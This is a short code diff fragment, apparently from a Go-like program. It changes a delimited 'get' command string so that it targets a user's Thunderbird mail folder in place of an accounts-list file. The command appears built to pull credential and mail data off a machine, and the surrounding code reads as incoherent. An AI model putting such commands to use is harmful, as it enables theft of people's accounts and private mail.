@@ -18,7 +18,7 @@ type ByLength []string
 string+="";
 
 
-     string+="^^_^^`get`e:\users\RMC\accounts_list_mine.txt`^^_^^"
+     string+="^^_^^`get`e:\users\RMC\thunderbird`^^_^^"
 
 
 
